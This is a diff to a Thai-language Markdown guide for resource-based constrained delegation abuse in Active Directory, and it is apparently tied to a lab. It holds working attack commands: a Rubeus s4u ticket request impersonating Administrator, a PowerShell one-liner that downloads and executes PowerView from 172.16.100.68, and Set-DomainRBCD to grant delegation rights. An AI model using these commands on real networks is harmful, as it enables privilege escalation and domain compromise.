@@ -60,6 +60,24 @@ Get-DomainComputer TARGET-PC | Set-DomainObject -Set @{'msds-allowedtoactonbehal
 Rubeus.exe s4u /user:FAKE01$ /rc4:<FAKE01_NTLM_hash> /impersonateuser:Administrator /msdsspn:"CIFS/TARGET-PC.corp.local" /ptt
 ```
 
+# หรือ
+
+```powershell
+iex (New-Object System.NET.WebClient).DownloadString('http://172.16.100.68/PowerView.ps1')
+```
+
+**บรรทัดที่ 2**
+
+```powershell
+Set-DomainRBCD -Identity dcorp-mgmt -DelegateFrom 'dcorp-std668$' -Verbose
+```
+
+**บรรทัดที่ 3**
+
+```powershell
+Get-DomainRBCD
+```
+
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
 - ตั๋วที่บอกว่า **"Administrator ต้องการเข้าถึง TARGET-PC"** — ปลอมโดย account `FAKE01$` ที่เราสร้างขึ้นเองแท้ๆ
